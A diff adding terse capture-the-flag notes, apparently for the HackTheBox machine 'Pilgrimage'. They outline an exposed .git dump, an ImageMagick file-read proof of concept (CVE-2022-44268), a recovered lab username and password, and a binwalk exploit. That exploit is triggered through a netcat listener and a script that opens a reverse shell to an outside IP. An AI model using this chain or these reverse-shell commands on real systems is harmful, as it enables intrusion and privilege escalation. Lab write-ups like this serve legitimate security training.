@@ -1,0 +1,18 @@
+--> http://pilgrimage.htb/.git
+$ git-dumper http://pilgrimage.htb/.git
+
+--> imagemagick, ImageMagick LFI PoC [CVE-2022-44268]
+--> /var/db/pilgrimage
+
+user: emily
+pass: abigchonkyboi123
+
+/usr/sbin/malwarescan.sh:
+/usr/local/bin/binwalk -e "$filename"
+
+--> binwalk v.2.3.2
+
+binwalkexploit.py
+$ nc -lvnp 4554
+emily$ python3 kev.py test.png 10.10.16.68 4554
+emily$ cp binwalk_exploit.png /var/www/pilgrimage.htb/shrunk/643464.png
